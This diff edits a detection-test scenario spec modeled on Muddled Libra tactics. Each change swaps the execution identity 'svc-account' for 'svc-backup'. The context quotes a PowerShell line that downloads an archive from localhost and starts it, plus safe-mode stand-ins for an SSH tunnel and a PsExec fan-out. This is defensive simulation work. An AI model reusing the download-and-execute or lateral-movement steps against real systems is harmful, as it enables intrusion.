@@ -16,7 +16,7 @@
 | **Evidence set** | `TC-IR-04`, `TC-EDR-05` |
 | **POV payload** | `POV-SC-039` |
 | **Execution modes** | pull · push |
-| **Execution identity** | default `svc-account` · options `www-data` `root` |
+| **Execution identity** | default `svc-backup` · options `www-data` `root` |
 | **Methodology** | `F1` Endpoint Signal Injection & Detection Accuracy |
 | **Primary KPI** | MTTD |
 | **Threshold** | kpi: `MTTD`, op: `≤`, value: `300.0`, unit: `seconds` |
@@ -24,7 +24,7 @@
 | **Correlation window** | 900s |
 | **Stitching key** | `src_host` |
 | **Planes required in incident** | `EDR` · `NDR` |
-| **Causality group owner** | `bash` as `svc-account` |
+| **Causality group owner** | `bash` as `svc-backup` |
 | **Threat report** | [Muddled Libra's Operational Playbook — Unit 42](https://unit42.paloaltonetworks.com/muddled-libra-ops-playbook/) |
 | **Tags** | `edr` `abioc` `lateral-tool-transfer` `t1570` `muddled-libra` `scattered-spider` `psexec` `tunneling` `cross-plane-correlation` `v2.0-methodology` |
 
@@ -46,7 +46,7 @@ chain. Mean time from deviation to alert is within the MTTD budget.
 
 ### 1. T1570 — archive download from attacker S3 over HTTPS spawns a never-before-seen tunneler
 
-`id: step-01` · identity `svc-account` · [`T1570`](https://attack.mitre.org/techniques/T1570/) · platforms `linux` `windows`
+`id: step-01` · identity `svc-backup` · [`T1570`](https://attack.mitre.org/techniques/T1570/) · platforms `linux` `windows`
 
 ```bash
 set -e
@@ -77,7 +77,7 @@ Invoke-WebRequest https://127.0.0.1/goon.zip -OutFile goon.zip; Start-Process .\
 
 ### 2. T1021.004 — long-lived TCP/443 SSH tunnel to attacker infrastructure
 
-`id: step-02` · identity `svc-account` · [`T1021.004`](https://attack.mitre.org/techniques/T1021/004/) · platforms `linux` `windows` · descends from `step-01` via `endpoint_network_stitch`
+`id: step-02` · identity `svc-backup` · [`T1021.004`](https://attack.mitre.org/techniques/T1021/004/) · platforms `linux` `windows` · descends from `step-01` via `endpoint_network_stitch`
 
 ```bash
 # SAFE-MODE stand-in for the persistent ~15h chisel SSH tunnel over 443.
@@ -92,7 +92,7 @@ echo 'cortexsim-edr-015-tcp443-tunnel-safe-marker'
 
 ### 3. T1021.002 — PsExec / RDP remote-service fan-out to internal peers
 
-`id: step-03` · identity `svc-account` · [`T1021.002`](https://attack.mitre.org/techniques/T1021/002/) · platforms `windows` · descends from `step-01` via `shared_entity`
+`id: step-03` · identity `svc-backup` · [`T1021.002`](https://attack.mitre.org/techniques/T1021/002/) · platforms `windows` · descends from `step-01` via `shared_entity`
 
 ```bash
 WORK=/tmp/cortexsim_edr015; mkdir -p "$WORK"
